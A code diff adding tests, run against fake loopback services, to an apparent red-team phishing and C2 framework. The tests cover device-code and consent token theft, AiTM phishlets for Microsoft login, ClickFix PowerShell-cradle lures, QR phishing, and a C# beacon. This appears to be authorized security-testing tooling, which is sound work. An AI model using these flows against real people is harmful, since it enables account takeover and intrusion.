@@ -455,6 +455,339 @@ def main() -> int:
     check("browser UA not flagged", not is_scanner_ua(
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36"))
 
+    # 18. Token-first ops (1.2): fake IdP + fake Graph on loopback
+    import base64 as _b64_18
+    import hashlib as _hl_18
+    import urllib.parse as _up_18
+    from http.server import BaseHTTPRequestHandler as _BHR18, ThreadingHTTPServer as _THS18
+
+    _fake_state = {"token_polls": 0, "graph_hits": 0}
+
+    def _fake_jwt():
+        def seg(obj):
+            raw = json.dumps(obj, separators=(",", ":")).encode()
+            return _b64_18.urlsafe_b64encode(raw).decode().rstrip("=")
+        return seg({"alg": "none", "typ": "JWT"}) + "." + seg(
+            {"email": "victim@acme.example", "upn": "victim@acme.example"}) + ".sig"
+
+    class _FakeIdP(_BHR18):
+        def log_message(self, *a):
+            pass
+
+        def _send(self, code, obj):
+            body = json.dumps(obj).encode()
+            self.send_response(code)
+            self.send_header("Content-Type", "application/json")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def _form(self):
+            ln = int(self.headers.get("Content-Length") or 0)
+            raw = self.rfile.read(ln).decode() if ln else ""
+            return {k: v[0] for k, v in _up_18.parse_qs(raw).items()}
+
+        def do_POST(self):
+            path = _up_18.urlsplit(self.path).path
+            form = self._form()
+            if path.endswith("/devicecode"):
+                self._send(200, {"device_code": "dc-123", "user_code": "ABCD-EFGH",
+                                 "verification_uri": "https://microsoft.com/devicelogin",
+                                 "expires_in": 900, "interval": 1})
+            elif path.endswith("/oauth2/v2.0/token") or path.endswith("/token"):
+                grant = form.get("grant_type", "")
+                if grant == "urn:ietf:params:oauth:grant-type:device_code":
+                    _fake_state["token_polls"] += 1
+                    if _fake_state["token_polls"] < 2:
+                        self._send(400, {"error": "authorization_pending"})
+                    else:
+                        self._send(200, {"access_token": "at-fake", "refresh_token": "rt-fake",
+                                         "id_token": _fake_jwt(), "token_type": "Bearer",
+                                         "expires_in": 3600, "scope": "Mail.Read"})
+                elif grant == "authorization_code":
+                    if form.get("code") == "good-code" and len(form.get("code_verifier", "")) >= 43:
+                        self._send(200, {"access_token": "at-consent", "refresh_token": "rt-consent",
+                                         "id_token": _fake_jwt(), "token_type": "Bearer",
+                                         "expires_in": 3600, "scope": "Mail.Read Mail.Send"})
+                    else:
+                        self._send(400, {"error": "invalid_grant"})
+                elif grant == "refresh_token" and form.get("refresh_token"):
+                    self._send(200, {"access_token": "at-fake-2", "refresh_token": "rt-fake-2",
+                                     "expires_in": 3600, "scope": "Mail.Read"})
+                else:
+                    self._send(400, {"error": "unsupported_grant_type"})
+            elif path.endswith("/me/events"):
+                _fake_state["graph_hits"] += 1
+                self._send(201, {"id": "ev1", "subject": form.get("subject", "")})
+            elif path.endswith("/messageRules"):
+                _fake_state["graph_hits"] += 1
+                self._send(201, {"id": "rule1"})
+            elif path.endswith("/sendMail"):
+                _fake_state["graph_hits"] += 1
+                self._send(202, {})
+            else:
+                self._send(404, {"error": "not_found"})
+
+        def do_GET(self):
+            path = _up_18.urlsplit(self.path).path
+            if path.endswith("/me"):
+                _fake_state["graph_hits"] += 1
+                self._send(200, {"id": "u1", "mail": "victim@acme.example", "displayName": "Victim"})
+            elif path.endswith("/messages"):
+                _fake_state["graph_hits"] += 1
+                self._send(200, {"value": [{"id": "m1", "subject": "Hello",
+                                            "from": {"emailAddress": {"address": "a@b.example"}},
+                                            "receivedDateTime": "2026-12-01T00:00:00Z"}]})
+            else:
+                self._send(404, {"error": "not_found"})
+
+    _fake_srv = _THS18(("127.0.0.1", 0), _FakeIdP)
+    _fake_port = _fake_srv.server_address[1]
+    _fake_base = f"http://127.0.0.1:{_fake_port}"
+    threading.Thread(target=_fake_srv.serve_forever, daemon=True).start()
+    try:
+        from segf.identity.device import poll_device_flows, start_device_flows
+        _dc_camp = store.campaign("mfa-wave-1", eid)
+        _dc_targets = store.targets(int(_dc_camp["id"]))
+        _started = start_device_flows(store, scope, "mfa-wave-1", provider_name="microsoft",
+                                      client_id="fake-client", tenant="common",
+                                      endpoint_base=_fake_base,
+                                      scopes=["openid", "offline_access"], limit=1)
+        check("device-code flow started per target",
+              _started["flows"] and _started["flows"][0]["status"] == "pending"
+              and _started["flows"][0]["user_code"] == "ABCD-EFGH", f"({_started['flows']})")
+        _dc_token = _started["flows"][0]["token"]
+        _polled = poll_device_flows(store, scope, "mfa-wave-1", timeout=60)
+        _dc_row = store.token_record(int(_started["flows"][0]["flow_id"]))
+        check("device-code poll captures tokens",
+              _polled["completed"] == 1 and _dc_row["status"] == "complete"
+              and _dc_row["access_token"] == "at-fake" and _dc_row["refresh_token"] == "rt-fake")
+        check("device-code target marked token",
+              store.target_by_token(_dc_token)["token_at"] is not None)
+
+        # Consent (PKCE) flow + redeem
+        from segf.identity.consent import create_consent_flow, redeem_consent_code
+        from segf.identity.providers import make_provider, pkce_pair
+        _ver, _chal = pkce_pair()
+        _expect = _b64_18.urlsafe_b64encode(_hl_18.sha256(_ver.encode()).digest()).decode().rstrip("=")
+        check("pkce S256 pair", _expect == _chal)
+        _prov = make_provider("microsoft", tenant="common", base_url=_fake_base)
+        _person2 = _dc_targets[1] if len(_dc_targets) > 1 else _dc_targets[0]
+        _consent = create_consent_flow(
+            store, eid, _prov, client_id="fake-client",
+            redirect_uri="http://127.0.0.1:18103/oauth/callback",
+            scopes=["openid", "offline_access"], campaign_id=int(_dc_camp["id"]),
+            person_id=int(_person2["person_id"]), target_token=_person2["token"],
+            endpoint_base=_fake_base)
+        check("consent url carries pkce + prompt",
+              "code_challenge=" in _consent["url"] and "prompt=consent" in _consent["url"])
+        _crow = store.token_record(int(_consent["flow_id"]))
+        _redeemed = redeem_consent_code(store, _crow, "good-code")
+        _crow2 = store.token_record(int(_consent["flow_id"]))
+        check("consent code redeemed to tokens",
+              _redeemed["status"] == "complete" and _crow2["refresh_token"] == "rt-consent"
+              and _crow2["code_verifier"] == "")
+
+        # Post-capture playbook: dry-run makes no network calls; live hits fake Graph
+        from segf.identity.postcapture import run_playbook
+        _spec18 = {"name": "t18", "steps": [
+            {"name": "whoami", "action": "me"},
+            {"name": "snapshot", "action": "mailbox_snapshot", "top": 1},
+            {"name": "invite", "action": "calendar_invite", "subject": "Sync",
+             "start": "2026-12-11T09:00:00", "end": "2026-12-11T09:30:00",
+             "attendees": ["boss@acme.example"]}]}
+        _hits_before = _fake_state["graph_hits"]
+        _dry = run_playbook(store, scope, _dc_row, _spec18, live=False)
+        check("playbook dry-run is network-free",
+              all(s["status"] == "dry_run" for s in _dry["steps"])
+              and _fake_state["graph_hits"] == _hits_before)
+        _live = run_playbook(store, scope, _dc_row, _spec18, live=True,
+                             authorization="SOW-2026-014",
+                             graph_base=f"{_fake_base}/v1.0")
+        check("playbook live executes against Graph",
+              all(s["status"] == "ok" for s in _live["steps"]) and _live["ok"] == 3,
+              f"({_live['steps']})")
+        _caps18 = store.captures(int(_dc_camp["id"]))
+        check("playbook steps recorded as captures",
+              sum(1 for c in _caps18 if c["kind"] == "postcapture_step") >= 3)
+        _blocked_spec = {"name": "blocked18", "steps": [
+            {"name": "x", "action": "me", "category": scope.forbidden_actions[0]}]}
+        _blocked = run_playbook(store, scope, _dc_row, _blocked_spec, live=True,
+                                authorization="SOW-2026-014", graph_base=f"{_fake_base}/v1.0")
+        check("playbook forbidden category blocked", _blocked["steps"][0]["status"] == "blocked")
+
+        # Landing themes: clickfix / device / bitb + oauth callback
+        _tok_a = _dc_targets[0]["token"]
+        _tok_b = _person2["token"]
+        _cf = Landing(store, LandingConfig(campaign="mfa-wave-1", engagement=scope.engagement, host="127.0.0.1", port=18101,
+                                           theme="clickfix",
+                                           clickfix_command="powershell -c run {token}"))
+        _cf.start(); time.sleep(0.4)
+        try:
+            _st, _body = http_get(f"http://127.0.0.1:18101/t/{_tok_a}")
+            check("clickfix landing copies cradle", _st == 200 and "clipboard" in _body
+                  and _tok_a in _body and "Windows" in _body,
+                  f"(status={_st} tok_in={_tok_a in _body} body={_body[:160]!r})")
+        finally:
+            _cf.server.stop()
+        store.add_token_record(eid, "microsoft", "device_pending",
+                               campaign_id=int(_dc_camp["id"]), person_id=int(_person2["person_id"]),
+                               target_token=_tok_b, client_id="fake-client", tenant="common",
+                               status="pending", user_code="WXYZ-1234",
+                               verification_uri="https://microsoft.com/devicelogin")
+        _dv = Landing(store, LandingConfig(campaign="mfa-wave-1", engagement=scope.engagement, host="127.0.0.1", port=18102,
+                                           theme="device"))
+        _dv.start(); time.sleep(0.4)
+        try:
+            _st, _body = http_get(f"http://127.0.0.1:18102/t/{_tok_b}")
+            check("device landing shows bound user code", _st == 200 and "WXYZ-1234" in _body
+                  and "microsoft.com/devicelogin" in _body, f"(status={_st} body={_body[:160]!r})")
+        finally:
+            _dv.server.stop()
+        _bitb = Landing(store, LandingConfig(campaign="mfa-wave-1", engagement=scope.engagement, host="127.0.0.1", port=18104,
+                                             theme="bitb",
+                                             bitb_url="https://login.microsoftonline.com/common/oauth2/v2.0/authorize"))
+        _bitb.start(); time.sleep(0.4)
+        try:
+            _st, _body = http_get(f"http://127.0.0.1:18104/t/{_tok_a}")
+            check("bitb landing renders fake chrome", _st == 200 and "login.microsoftonline.com" in _body
+                  and 'action="/login' in _body, f"(status={_st} body={_body[:160]!r})")
+        finally:
+            _bitb.server.stop()
+        _cb_flow = create_consent_flow(
+            store, eid, _prov, client_id="fake-client",
+            redirect_uri="http://127.0.0.1:18103/oauth/callback",
+            scopes=["openid", "offline_access"], campaign_id=int(_dc_camp["id"]),
+            person_id=int(_person2["person_id"]), target_token=_tok_b, endpoint_base=_fake_base)
+        _cb = Landing(store, LandingConfig(campaign="mfa-wave-1", engagement=scope.engagement, host="127.0.0.1", port=18103,
+                                           idp_base=_fake_base))
+        _cb.start(); time.sleep(0.4)
+        try:
+            _st, _body = http_get(f"http://127.0.0.1:18103/oauth/callback?code=good-code&state={_cb_flow['state']}")
+            _cb_row = store.token_record(int(_cb_flow["flow_id"]))
+            check("oauth callback route redeems consent", _st == 200 and _cb_row["status"] == "complete"
+                  and _cb_row["access_token"] == "at-consent", f"(status={_st})")
+        finally:
+            _cb.server.stop()
+
+        # Refresh path against fake IdP
+        from segf.identity.providers import exchange_refresh
+        _ref = exchange_refresh(_prov, "fake-client", "rt-fake")
+        check("refresh exchange rotates tokens", _ref["access_token"] == "at-fake-2")
+    finally:
+        _fake_srv.shutdown()
+
+    # 18b. Phishlets, egress templating, domain age, report redaction
+    from segf.aitm.phishlets import load_phishlet as _load_pl
+    from segf.aitm.proxy import Proxy as _PX18, ProxyConfig as _PC18
+    _pl = _load_pl("microsoft")
+    _vars18 = {"pub_origin": "https://login.example.com", "pub_host": "login.example.com",
+               "up_origin": "https://login.microsoftonline.com", "up_host": "login.microsoftonline.com",
+               "pub_origin_escaped": "https:\\/\\/login.example.com"}
+    _pl_out = _pl.apply_text('{"u":"https:\\/\\/login.microsoftonline.com\\/common"}',
+                             "login.microsoftonline.com", _vars18)
+    check("phishlet sub-filter rewrites escaped origin", "login.example.com" in _pl_out
+          and "microsoftonline" not in _pl_out)
+    _pl_toks = _pl.extract(body=b'{"accessToken":"tok123"}',
+                           set_cookie_text="ESTSAUTH=abc123; Path=/", cookie_text="",
+                           up_host="login.microsoftonline.com")
+    check("phishlet extracts cookie + body tokens",
+          _pl_toks.get("ESTSAUTH") == "abc123" and _pl_toks.get("access_token_body") == "tok123")
+    _px18 = _PX18(_PC18(upstream="https://login.microsoftonline.com",
+                        public_base="https://login.example.com", phishlet=_pl,
+                        behind_proxy=True), store)
+    _rew18 = _px18._rewrite_body(b'{"h":"login.microsoftonline.com","v":1}',
+                                 [("Content-Type", "application/json")])
+    check("proxy applies phishlet in body rewrite", b"login.example.com" in _rew18)
+    from segf.util import resolve_egress_proxy as _rep18
+    _pmeta = {"meta": json.dumps({"geo": {"country": "us", "city": "New York"}})}
+    _e1, _s1 = _rep18("http://u-country-{country}-city-{city}-session-{session}:p@gate.example:8080", _pmeta)
+    _e2, _s2 = _rep18("http://u-session-{session}@gate.example:8080", None)
+    check("egress proxy geo/session templating",
+          "country-US" in _e1 and "city-New_York" in _e1 and len(_s1) == 10 and _s1 != _s2)
+    from segf.infra.age import check_domain_age as _cda18, parse_rdap_age as _pra18, registrable_domain as _rd18
+    import datetime as _dt18
+    _age18 = _pra18({"events": [{"eventAction": "registration", "eventDate": "2026-12-01T00:00:00Z"}]},
+                    at=_dt18.datetime(2026, 12, 10, tzinfo=_dt18.timezone.utc))
+    check("rdap age parse + registrable domain",
+          _age18 == 9 and _rd18("login.example.co.uk") == "example.co.uk")
+    _chk18 = _cda18("login.example.com", 30, fetcher=lambda d: {
+        "events": [{"eventAction": "registration", "eventDate": "2026-12-01T00:00:00Z"}]})
+    check("domain age guard flags fresh domain", _chk18["ok"] is False and _chk18["age_days"] is not None)
+    from segf.report.report import _redact_capture as _rc18
+    _red18 = _rc18("oauth_token", {"provider": "microsoft", "access_token": "secret123",
+                                   "refresh_token": "refresh456"})
+    check("report redacts oauth tokens", "secret123" not in str(_red18)
+          and "refresh456" not in str(_red18) and _red18.get("access_token_sha256_prefix"))
+
+    # 18c. ClickFix + quishing lures, C# beacon, new pretexts
+    from segf.lures.gen import build_clickfix as _bcf18, build_quish_html as _bqh18, build_quish_pdf as _bqp18
+    _cfp = _bcf18(tmp / "cf.html", "powershell -c cradle", os_name="macos")
+    _cf_text = _cfp.read_text(encoding="utf-8")
+    check("clickfix lure carries command + clipboard js",
+          "clipboard" in _cf_text and "powershell -c cradle" in _cf_text and "Spotlight" in _cf_text)
+    _qhp = _bqh18(tmp / "q.html", "http://127.0.0.1:18099/t/abc123")
+    _qh_text = _qhp.read_text(encoding="utf-8")
+    check("quish html has qr svg", "<svg" in _qh_text and _qh_text.count("<rect") > 100)
+    _qpp = _bqp18(tmp / "q.pdf", "http://127.0.0.1:18099/t/abc123")
+    _qp_bytes = _qpp.read_bytes()
+    check("quish pdf draws qr rects", _qp_bytes.startswith(b"%PDF") and _qp_bytes.count(b" re f") > 100)
+    _bundle3 = build_bundle(tmp / "bundle3", stager_url="http://127.0.0.1:9/stager.ps1",
+                            host="files.example", clickfix_command="cradle-cmd",
+                            quish_url="http://127.0.0.1:18099/t/xyz")
+    check("bundle includes clickfix + quish",
+          Path(_bundle3.get("clickfix", "")).exists() and Path(_bundle3.get("quish_pdf", "")).exists())
+    from segf.c2.csbeacon import compile_cs_beacon as _ccb18, find_csc as _fcsc18, write_cs_beacon as _wcb18
+    _cs_path = _wcb18(tmp / "beacon.cs", "https://cdn.example.com", psk_from("cs-test-psk"))
+    _cs_text = _cs_path.read_text(encoding="utf-8")
+    _csc18 = _fcsc18()
+    if _csc18:
+        _exe18 = _ccb18(_cs_path, tmp / "beacon18.exe")
+        check("c# beacon compiles with csc", _exe18.exists() and _exe18.stat().st_size > 10000)
+        import subprocess as _sp18
+        _cs_psk18 = psk_from("cs-e2e-psk-" + "1" * 40)
+        _cs_src18 = _wcb18(tmp / "beacon_e2e.cs", "http://127.0.0.1:19556", _cs_psk18, interval=5, jitter=0.1)
+        _cs_exe18 = _ccb18(_cs_src18, tmp / "beacon_e2e.exe")
+        _cs_srv18 = C2(store, _cs_psk18, engagement=scope.engagement, interval=5, host="127.0.0.1", port=19556)
+        _cs_srv18.start(); time.sleep(0.5)
+        try:
+            def _run_cs18():
+                return _sp18.run([str(_cs_exe18), "--once"], capture_output=True, text=True, timeout=60)
+            _known18 = {int(s["id"]) for s in store.sessions(eid)}
+            _cs_sid18 = 0
+            for _try18 in range(4):
+                _run_cs18()
+                _new18 = [int(s["id"]) for s in store.sessions(eid) if int(s["id"]) not in _known18]
+                if _new18:
+                    _cs_sid18 = _new18[0]
+                    break
+                time.sleep(0.5)
+            _cs_tid18 = add_task(store, _cs_sid18, "sysinfo") if _cs_sid18 else 0
+            _run_cs18(); _run_cs18()
+            _cs_tasks18 = store.tasks(_cs_sid18) if _cs_sid18 else []
+            _cs_ok18 = any(t["id"] == _cs_tid18 and t["status"] == "done"
+                           and "host" in (t["output"] or "") for t in _cs_tasks18)
+            check("c# beacon e2e (register/task/output)", _cs_ok18,
+                  f"(sid={_cs_sid18} tasks={[(t['id'], t['status']) for t in _cs_tasks18]})")
+        finally:
+            _cs_srv18.server.stop()
+    else:
+        check("c# beacon compiles with csc", "__PSKHEX__" not in _cs_text, "(no csc on host, source checked)")
+    check("c# beacon source substituted", "__URL__" not in _cs_text and "cdn.example.com" in _cs_text
+          and "V2Encrypt" in _cs_text)
+    _lib18 = Library()
+    _new_ids = {"device-multifactor", "consent-grant", "clickfix-verify",
+                "quishing-document", "vishing-voice-helpdesk"}
+    check("new pretexts registered", _new_ids.issubset(set(_lib18.ids())))
+    from segf.pretext.engine import render_email as _render_email18
+    _d18 = _render_email18(_lib18, "device-multifactor", {"name": "Vic Tim", "email": "v@acme.example"},
+                        token="tok18", link="http://127.0.0.1:18099/t/tok18",
+                        company="Acme", sender_domain="mail.example.com",
+                        extra={"user_code": "ABCD-EFGH",
+                               "verification_uri": "https://microsoft.com/devicelogin"})
+    check("device pretext injects real user code", "ABCD-EFGH" in _d18.text
+          and "microsoft.com/devicelogin" in _d18.text)
+
     print()
     if FAILURES:
         print(f"FAILED ({len(FAILURES)}): {', '.join(FAILURES)}")
